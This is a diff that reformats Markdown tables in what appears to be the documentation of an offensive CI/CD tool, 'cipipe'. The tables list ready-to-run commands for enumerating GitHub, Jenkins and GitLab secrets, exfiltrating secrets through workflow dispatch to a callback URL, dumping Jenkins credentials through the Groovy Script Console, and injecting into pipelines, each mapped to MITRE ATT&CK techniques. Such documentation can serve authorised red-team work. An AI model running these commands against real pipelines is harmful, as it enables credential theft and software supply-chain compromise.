@@ -38,7 +38,7 @@ curl -s -H "Private-Token: $GITLAB_TOKEN" "$GITLAB_URL/api/v4/user" | jq .userna
 ### Phase 1 — Reconnaissance
 
 | Action | Command | Purpose |
-|--------|---------|---------|
+| -------- | --------- | --------- |
 | List GitHub secrets | `cipipe gh_secrets --repo OWNER/REPO --method list` | Enumerate repository and environment secret names |
 | Jenkins credentials | `cipipe jenkins_creds --url URL --method api` | List credential store entries |
 | GitLab variables | `cipipe gitlab_tokens --url URL --project-id ID` | Enumerate CI/CD variables and tokens |
@@ -46,7 +46,7 @@ curl -s -H "Private-Token: $GITLAB_TOKEN" "$GITLAB_URL/api/v4/user" | jq .userna
 ### Phase 2 — Secret Extraction
 
 | Action | Command | Purpose |
-|--------|---------|---------|
+| -------- | --------- | --------- |
 | GitHub dispatch | `cipipe gh_secrets --repo OWNER/REPO --method dispatch --callback-url URL` | Exfiltrate secrets via workflow dispatch |
 | Jenkins console | `cipipe jenkins_creds --url URL --method console` | Extract credentials via Groovy Script Console |
 | GitHub logs | `cipipe gh_secrets --repo OWNER/REPO --method logs` | Search workflow logs for leaked secrets |
@@ -75,7 +75,7 @@ cipipe cleanup_ci
 ## Program Reference
 
 | Program | Technique | MITRE ATT&CK |
-| ---------|-----------|---------------|
+| --------- | ----------- | --------------- |
 | gh_secrets | GitHub Actions secret extraction | T1552.004 — Private Keys |
 | jenkins_creds | Jenkins credential dump | T1555 — Credentials from Password Stores |
 | pipeline_inject | CI/CD pipeline injection | T1195.002 — Compromise Software Supply Chain |
